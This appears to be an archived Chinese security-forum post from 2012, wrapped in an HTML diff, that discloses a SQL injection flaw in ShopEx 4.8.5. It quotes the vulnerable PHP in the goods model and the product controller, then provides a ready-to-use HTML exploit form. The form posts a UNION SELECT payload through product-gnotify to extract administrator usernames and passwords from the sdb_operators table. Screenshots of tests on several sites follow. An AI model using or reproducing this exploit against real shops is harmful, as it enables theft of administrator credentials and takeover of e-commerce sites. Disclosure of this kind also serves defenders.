@@ -1,0 +1,214 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>Shopex 4.8.5 SQL Injection  注射注射注射~</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>Shopex 4.8.5 SQL Injection  注射注射注射~</h1>
+
+<div class="meta">
+
+作者：Rices
+
+<br>
+
+发布时间：2012-06-18 17:29:54
+
+<br>
+
+浏览：10178
+
+&nbsp;&nbsp;
+
+评论：63
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">Shopex 4.8.5 SQL Injection  注射注射注射~</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2012-06-18 17:29:54</span>
+<span class="meta_comments"><a href="articles-20420.html#comments">63</a></span>
+                        <span class="meta_author"><a href="members-profile-5336.html" title="Rices" rel="author" class="article-meta-data"><i class="fa fa-user"></i>Rices</a></span>
+                        <span class="meta_eyes">10178</span>
+                        <span class="meta_thumbs_up">2</span>                                            </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap"><br>
+<br>
+<font color="#ff0000">大牛们 你们还在犹豫神马?&nbsp;&nbsp;赶紧发帖啊....&nbsp;&nbsp;你们不发&nbsp;&nbsp;那只好我来破这个处了<img src="images/smilies/default/bq23.gif" smilieid="390" border="0" alt=""> <br>
+正好这两天电信抽风所以就抽空读了下 </font><br>
+<br>
+<br>
+<font color="#0000ff">漏洞核心函数 \core\model_v5\trading\mdl.goods.php&nbsp;&nbsp;由于是zend解密出来的 具体行数就不贴了</font><div id="code0"><pre><code class="php">&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; function getproducts( $gid, $pid = 0 )&nbsp;&nbsp;//注入注入注入注入注入注入注入注入注入注入注入注入注入注入注入注入注入注入<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $sqlWhere = "";<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; if ( 0 &lt; $pid )<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $sqlWhere = " AND A.product_id = ".$pid; //没过滤 ~~~~~~&nbsp;&nbsp;fuck之<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; }<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $sql = "SELECT A.*,B.image_default FROM sdb_products AS A LEFT JOIN sdb_goods AS B ON A.goods_id=B.goods_id WHERE A.goods_id=".intval( $gid ).$sqlWhere;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; return $this-&gt;db-&gt;select( $sql );<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; }</code></pre></div><font color="#0000ff">\core\shop\controller\ctl.product.php 文件调用</font><div id="code1"><pre><code class="php">&nbsp; &nbsp; function gnotify($goods_id=0,$product_id=0){<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; //print_r($_POST);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; //exit;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;if($_POST['goods']['goods_id']){<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;$goods_id = $_POST['goods']['goods_id'];<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;$product_id = $_POST['goods']['product_id']; //POST没初始化也没过滤<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;$this-&gt;id =$goods_id;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$objGoods = &amp;$this-&gt;system-&gt;loadModel('trading/goods');<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;//echo $goods_id." - ".$product_id;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;//exit;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$aProduct = $objGoods-&gt;getProducts($goods_id, $product_id); //直接带进去了 还解释么??<br>
+<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$this-&gt;pagedata['goods'] = $aProduct[0];<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;if($this-&gt;member[member_id]){<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;$objMember = &amp;$this-&gt;system-&gt;loadModel('member/member');<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;$aMemInfo = $objMember-&gt;getFieldById($this-&gt;member[member_id], array('email'));<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;$this-&gt;pagedata['member'] = $aMemInfo;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}<br>
+<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$this-&gt;output();<br>
+&nbsp; &nbsp; }</code></pre></div><font color="#0000ff">EXP: 保存为html使用即可</font><div id="code2"><pre><code class="javascript">&lt;script language="javascript"&gt;<br>
+&nbsp; &nbsp; function expstart() {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; var url = document.forms[0].url.value;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; if(url != ""){<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; if(url.search("http://") &lt; 0 &amp;&amp; url.search("https://") &lt; 0){<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; url = "http://" + url;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; }<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; document.submit_url.action = url + "/?product-gnotify";<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}else{<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;&nbsp; &nbsp; &nbsp; &nbsp; alert("Hello Hacker!!!");<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}<br>
+&nbsp; &nbsp; }<br>
+&lt;/script&gt;<br>
+&lt;html&gt;<br>
+&lt;head&gt;<br>
+&lt;title&gt;Shopex 4.8.5 SQL Injection Exp [T00ls]&lt;/title&gt;<br>
+&lt;/head&gt;<br>
+&lt;body&gt;<br>
+&lt;h2&gt;Shopex 4.8.5 SQL Injection Exp (product-gnotify)&lt;/h2&gt;<br>
+&lt;form action="" method="post" name="submit_url"&gt;<br>
+&lt;input type="hidden" name="goods[goods_id]" value="3"&gt;<br>
+&lt;input type="hidden" name="goods[product_id]" value="1 and 1=2 union select 1,2,3,4,5,6,7,8,concat(0x245E,username,0x2D3E,userpass,0x5E24,0x20203C7370616E207374796C653D22636F6C6F723A20236666303030303B223E5430306C732E4E657420476F21476F21476F213C2F7370616E3E),10,11,12,13,14,15,16,17,18,19,20,21,22 from sdb_operators"&gt;<br>
+&lt;br&gt;&lt;span style="color: #ff0000;"&gt;Site: &lt;/span&gt;&lt;input type="text" name="url" value="http://127.0.0.1/shopex/"&gt;&lt;br&gt;&lt;br&gt;<br>
+&lt;input type="submit" value="Forum : T00ls.net&nbsp;&nbsp;By Rices<br>
+本程序只能用于网站安全检测<br>
+禁止用于非法途径,产生的一切后果与作者无关!"&gt;<br>
+&lt;/form&gt;&lt;br&gt;<br>
+&lt;span style="color: #ff0000;"&gt;Time: 2012.06.18&nbsp;&nbsp;Code: Rices&lt;/span&gt;<br>
+&lt;body&gt;<br>
+&lt;/html&gt;</code></pre></div><font color="#0000ff">随便测试了几个4.8.5版本的&nbsp;&nbsp;其他版本自己测试吧:</font><br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1206/12061817275aca6b9570cf7b4b.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1206/12061817275aca6b9570cf7b4b.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1206/1206181727db7cce5d7ca79ba5.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1206/1206181727db7cce5d7ca79ba5.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1206/12061817275aca6b9570cf7b4b.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1206/12061817275aca6b9570cf7b4b.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1206/1206181727e623d7a1e214efc0.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1206/1206181727e623d7a1e214efc0.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1206/1206181728dd8d62333d253736.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1206/1206181728dd8d62333d253736.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+</div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Web-articles.html">Web安全</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/00/53/36_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-5336.html"><span class="gif_sparkles" style="color: #000000; text-shadow: 2px 2px 5px #00FF00; font-weight: 800;">Rices</span></a><span class="posts">154篇文章</span><span class="posts">2133篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
